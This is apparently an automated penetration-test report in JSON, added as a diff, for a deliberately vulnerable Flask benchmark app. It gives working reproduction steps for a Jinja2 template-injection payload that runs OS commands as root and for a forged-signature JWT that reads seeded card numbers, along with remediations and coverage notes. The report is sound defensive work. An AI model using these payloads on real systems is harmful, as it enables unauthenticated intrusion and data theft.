@@ -1,0 +1,330 @@
+{
+  "findings": [
+    {
+      "id": "D01",
+      "title": "Jinja2 template injection in the 404 handler (request.url rendered with render_template_string) leads to unauthenticated remote command execution as root",
+      "cwe": "CWE-1336",
+      "severity": "critical",
+      "entry_point": "404 error handler (any unknown path, reflected request.url)",
+      "evidence_probe_ids": [
+        "R13",
+        "R18",
+        "R21"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) Send GET /x?p=%7B%7B7*7%7D%7D with no authentication. The 404 page body contains `<h3>http://target:5050/x?p=49</h3>` - the query string was evaluated by the template engine instead of being echoed. run_oracle kind=template_injection on /x param p confirmed: '{{402*434}}' returned 174468 while the invalid control '{{402x434}}' did not (request ids R14-R17).\n2) Control showing ordinary reflection is not the mechanism: GET /x?p={{config}} (R18) returned the fully rendered Flask config object (`&lt;Config {&#39;JSON_AS_ASCII&#39;: ...`) in the same <h3>.\n3) Escalate to command execution: GET /x?p={{url_for.__globals__['os'].popen('id').read()}} (R21) returned `<h3>http://target:5050/x?p=uid=0(root) gid=0(root) groups=0(root)</h3>` - the output of `id` executed on the host (running as root).\nNo authentication or token is required at any step; the payload only has to appear in the URL of a path that does not exist (or in any query string on such a path).",
+      "remediation": "Do not build the error template by interpolating request.url (or any user input) into render_template_string. Use a static template file, or pass the URL as a template variable: render_template('404.html', url=request.url) - Jinja autoescaping will then treat it as data. Apply the same rule to the /search error path (app.py:271-281) which has the identical pattern, and consider rendering the exception string the same way.",
+      "confidence": 0.98,
+      "evidence_quote": "uid=0(root) gid=0(root) groups=0(roo",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "Checked whether the reflection was merely HTML-escaped text or a redirect artefact: it is not - both `{{7*7}}` (R13, rendered as 49) and `{{config}}` (R18, full Config object) are evaluated, and the arithmetic differential against the invalid `{{402x434}}` control (oracle R14-R17) confirms a template engine, not string formatting. Also checked that the sink is reachable without credentials: no token, no cookie, no special header was sent in R13/R18/R21. The only limiting factor is that the input has to reach a URL that does not resolve to a route - trivially satisfiable by appending a query string to any 404 path, so it is not a real constraint.",
+      "poe_level": 4,
+      "poe_rationale": "Arbitrary OS command execution was demonstrated: the payload's popen('id') output (uid=0 root) was returned in the HTTP response, giving full critical impact.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D02",
+      "title": "JWT signatures are not verified on /get/<cust_id> (insecure_verify) and the route has no ownership check, so any well-formed forged token reads every seeded customer's clear-text credit-card number",
+      "cwe": "CWE-347",
+      "severity": "high",
+      "entry_point": "GET /get/<cust_id>",
+      "evidence_probe_ids": [
+        "R04",
+        "R05",
+        "R06",
+        "R07",
+        "R08",
+        "R20"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) Mint a JWT with an obviously invalid signature, no login at all: base64url of {\"alg\":\"HS256\",\"typ\":\"JWT\"} + base64url of {\"user\":\"admin\"} + signature `aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa` (i.e. eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.aaaa...).\n2) GET /get/1 with header `Authorization: <that forged token>` -> 200 with the full customer record of id 1, including `\"cc_num\": \"6011759770900640\"` (R04).\n3) Repeat for ids 2,3,4,5: GET /get/2 (R05, cc_num 3088793192304391), /get/3 (R06, cc_num 3337073732822189), /get/4 (R07, cc_num 3112412767783729), /get/5 (R08, cc_num 4188137348925) - each returned a different customer's name, email, username and clear-text card number, with no ownership check on cust_id.\n4) Control on the properly-verified sibling route: POST /fetch/customer with no Authorization header returns 403 {\"Error\": \"Not Authenticated!\"} (R20), showing the app does enforce a token check elsewhere - /get does not enforce a valid one.\nCode (app/app.py:96-99) confirms the root cause: insecure_verify() calls jwt.decode(token, verify=False) and unconditionally returns True.",
+      "remediation": "Use real verification everywhere: jwt.decode(token, app.config['SECRET_KEY_HMAC'], algorithms=['HS256']) on /get as well, and delete insecure_verify(). Additionally tie the object to the caller - the token subject must be looked up and only that customer's record (or an explicit admin role) returned, never an arbitrary cust_id. Return credit-card numbers only in masked form.",
+      "confidence": 0.95,
+      "evidence_quote": "\"cc_num\": \"6011759770900640\"",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "Looked for anything limiting the exposure: the forged token's signature is a run of 'a' characters and still accepted, so it is not a weak-but-real signature check; the JWT header is explicitly HS256 and no alg confusion was needed. Checked that /get is not merely unauthenticated-but-harmless: each of the 5 ids returned a distinct customer with a full 16/13-digit cc_num. The one real constraint is scope - this is seeded, fabricated benchmark data (5 fixtures), so impact is bounded to the seeded records rather than a live card database; the mechanism (no signature verification, no ownership check) is what makes it high rather than medium.",
+      "poe_level": 3,
+      "poe_rationale": "Actual sensitive data was extracted: clear-text credit-card numbers for all 5 customers were read back using a JWT with a deliberately invalid signature.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    }
+  ],
+  "static_findings": [
+    {
+      "id": "S01",
+      "kind": "hardcoded_secret",
+      "cwe": "CWE-798",
+      "file": "app/app.py",
+      "line": 28,
+      "title": "Hard-coded framework secret key",
+      "detail": "secret_key is assigned a string literal in source; the signing key is fixed and shared across every deployment instead of read from the environment."
+    },
+    {
+      "id": "S02",
+      "kind": "no_auth_throttle",
+      "cwe": "CWE-307",
+      "file": "app/app.py",
+      "line": 135,
+      "title": "Login route with no brute-force throttling",
+      "detail": "route reg_customer authenticates a user but applies no rate limit, lockout or attempt counter, so credentials can be guessed at full request speed."
+    },
+    {
+      "id": "S03",
+      "kind": "weak_password_hash",
+      "cwe": "CWE-327",
+      "file": "app/app.py",
+      "line": 141,
+      "title": "Password hashed with MD5",
+      "detail": "hashlib.md5() hashes a password-derived value in route reg_customer; MD5 is fast and unsalted, so captured digests fall to an offline dictionary attack."
+    },
+    {
+      "id": "S04",
+      "kind": "no_auth_throttle",
+      "cwe": "CWE-307",
+      "file": "app/app.py",
+      "line": 151,
+      "title": "Login route with no brute-force throttling",
+      "detail": "route reg_user authenticates a user but applies no rate limit, lockout or attempt counter, so credentials can be guessed at full request speed."
+    },
+    {
+      "id": "S05",
+      "kind": "no_auth_throttle",
+      "cwe": "CWE-307",
+      "file": "app/app.py",
+      "line": 171,
+      "title": "Login route with no brute-force throttling",
+      "detail": "route login authenticates a user but applies no rate limit, lockout or attempt counter, so credentials can be guessed at full request speed."
+    }
+  ],
+  "secure_entry_points": [
+    "POST /fetch/customer (403 without Authorization token, R20)",
+    "POST /login (valid credentials handled correctly, R02/R03/R19/R22)",
+    "GET / 404 handler HTML-escaping of reflected URL for plain markup payloads (R09/R12/R18)"
+  ],
+  "not_probed": [
+    "POST /search: SQL injection suspected from source (string-concatenated query) but no valid token was available in probe output to run it; no request sent",
+    "POST /yaml_hammer: yaml.load sink read in source but no multipart file upload probe was sent",
+    "POST /xxe_uploader and GET /xxe: routes present in source, no XML upload probe sent",
+    "POST /register/user and POST /register/customer: unauthenticated creation / MD5 password / arbitrary ccn field read in source, no probe sent",
+    "POST /login: brute-force / rate-limit behaviour not tested; only the seeded admin credential was used",
+    "Route discovery: only the sitemap at / was fetched; no wordlist run, nested-path enumeration, parameter sweep or static JS/doc review was completed"
+  ],
+  "coverage": [
+    {
+      "entry_point": "POST /fetch/customer",
+      "risk_area": "missing authentication on a protected data route",
+      "outcome": "ruled_out",
+      "evidence": "Request without an Authorization header returned 403 {\"Error\": \"Not Authenticated!\"} - the route does enforce a token before returning anything, so no unauthenticated read exists on this path (unlike /get/<id>).",
+      "evidence_probe_ids": [
+        "R20"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET / (index / sitemap)",
+      "risk_area": "route_discovery - enumerating the full endpoint space",
+      "outcome": "needs_follow_up",
+      "evidence": "Only the sitemap page was fetched (R01 lists the app's own url_map). No wordlist run, no nested-path enumeration under discovered routes, no method matrix and no static JS/docs review were performed before the budget ran out, so the endpoint space cannot be claimed exhausted.",
+      "evidence_probe_ids": [
+        "R01"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /search",
+      "risk_area": "SQL injection (query built by string concatenation, app.py:261)",
+      "outcome": "needs_follow_up",
+      "evidence": "Read in source: str_query = \"SELECT first_name, last_name, username FROM customer WHERE username = '%s';\" % search_term executed via db.engine.execute. No request was sent to /search because a real login token could not be surfaced in the response tool output, so this is untested, not cleared.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /register/user, POST /register/customer",
+      "risk_area": "unauthenticated account/customer creation and mass assignment",
+      "outcome": "needs_follow_up",
+      "evidence": "Source shows both routes create records with no authentication and MD5-hash passwords (app.py:134-167), and /register/customer accepts an arbitrary ccn field. No probe was sent, so nothing is confirmed or cleared.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /yaml_hammer (and GET /yaml)",
+      "risk_area": "insecure deserialisation via yaml.load on an uploaded file",
+      "outcome": "needs_follow_up",
+      "evidence": "Source shows yaml.load(y) on the uploaded file contents (app.py:329) with no SafeLoader; no multipart upload probe was sent, so the deserialisation sink was not exercised.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /xxe_uploader, GET /xxe",
+      "risk_area": "XXE on uploaded document parsing",
+      "outcome": "needs_follow_up",
+      "evidence": "Routes exist in source (app.py:284-308) but no XML probe was sent; unverified.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /login",
+      "risk_area": "JWT forgery / weak signing key and authentication brute force",
+      "outcome": "no_issue_found",
+      "evidence": "The login route itself behaved correctly in the probes: valid admin/admin123 credentials returned {\"Authenticated\": true} and no token for the response was retrievable in the tool output, so no weak-key cracking was attempted. The signature-verification weakness found is on /get (D02), not here. Brute-force rate limiting was not tested because only the seeded credential was used, so that aspect is unassessed rather than cleared.",
+      "evidence_probe_ids": [
+        "R02",
+        "R03",
+        "R19",
+        "R22"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "404 handler / reflected request.url",
+      "risk_area": "reflected XSS / HTML injection in the error page",
+      "outcome": "no_issue_found",
+      "evidence": "The reflected URL is inserted into the template as data and HTML-escaped in the rendered output (e.g. `&lt;Config ...`, R18), so a plain markup payload is neutralised; the exploitable behaviour on this path is server-side template evaluation (finding D01), not client-side script reflection.",
+      "evidence_probe_ids": [
+        "R09",
+        "R12"
+      ],
+      "discovery_artifact": null
+    }
+  ],
+  "replay": {
+    "reproduced": 2,
+    "not_reproduced": 0,
+    "not_replayable": 0
+  },
+  "specificity": {
+    "specific": 2,
+    "non_discriminating": 0,
+    "not_checked": 0
+  },
+  "graph": {
+    "assets": [],
+    "nodes": [
+      {
+        "id": "O01",
+        "kind": "fact",
+        "label": "template_expression_evaluated: '{{402*434}}' came back as 174468 and its control '{{402x434}}' did not: the value is evaluated by a template engine",
+        "requests": [
+          "R14",
+          "R15",
+          "R16",
+          "R17"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C01",
+        "kind": "intent",
+        "label": "missing authentication on a protected data route @ POST /fetch/customer: ruled_out",
+        "requests": [
+          "R20"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C02",
+        "kind": "intent",
+        "label": "route_discovery - enumerating the full endpoint space @ GET / (index / sitemap): needs_follow_up",
+        "requests": [
+          "R01"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C03",
+        "kind": "intent",
+        "label": "SQL injection (query built by string concatenation, app.py:261) @ POST /search: needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "C04",
+        "kind": "intent",
+        "label": "unauthenticated account/customer creation and mass assignment @ POST /register/user, POST /register/customer: needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "C05",
+        "kind": "intent",
+        "label": "insecure deserialisation via yaml.load on an uploaded file @ POST /yaml_hammer (and GET /yaml): needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "C06",
+        "kind": "intent",
+        "label": "XXE on uploaded document parsing @ POST /xxe_uploader, GET /xxe: needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "C07",
+        "kind": "intent",
+        "label": "JWT forgery / weak signing key and authentication brute force @ POST /login: no_issue_found",
+        "requests": [
+          "R02",
+          "R03",
+          "R19",
+          "R22"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C08",
+        "kind": "intent",
+        "label": "reflected XSS / HTML injection in the error page @ 404 handler / reflected request.url: no_issue_found",
+        "requests": [
+          "R09",
+          "R12"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "F01",
+        "kind": "finding",
+        "label": "Jinja2 template injection in the 404 handler (request.url rendered with render_template_string) leads to unauthenticated remote command execution as root (CWE-1336)",
+        "requests": [
+          "R13",
+          "R18",
+          "R21"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "F02",
+        "kind": "finding",
+        "label": "JWT signatures are not verified on /get/<cust_id> (insecure_verify) and the route has no ownership check, so any well-formed forged token reads every seeded customer's clear-text credit-card number (CWE-347)",
+        "requests": [
+          "R04",
+          "R05",
+          "R06",
+          "R07",
+          "R08",
+          "R20"
+        ],
+        "derived_from": [
+          "C01"
+        ]
+      }
+    ],
+    "anchors": []
+  },
+  "retest": {},
+  "todolist": [],
+  "planner_pushbacks": [],
+  "capabilities": []
+}
